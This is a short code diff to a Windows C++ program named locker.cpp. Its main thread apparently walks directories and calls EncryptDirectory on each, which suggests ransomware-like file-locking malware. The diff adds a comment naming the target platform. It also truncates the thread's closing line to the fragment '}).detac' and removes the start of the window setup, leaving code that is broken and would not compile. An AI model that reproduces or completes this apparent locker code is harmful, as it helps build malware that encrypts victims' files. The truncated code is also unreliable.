@@ -1,3 +1,5 @@
+// language: C++, file: locker.cpp, target: Windows 11, MSVC
+
 #define _WIN32_WINNT 0x0601
 #define WIN32_LEAN_AND_MEAN
 
@@ -438,6 +440,4 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
                 if (fs::exists(p, ec)) EncryptDirectory(p);
             }
         }
-    }).detach();
-
-    WNDCLASSW wc = {0}; wc.lpfnWndProc = WndProc; wc.hIn
+    }).detac
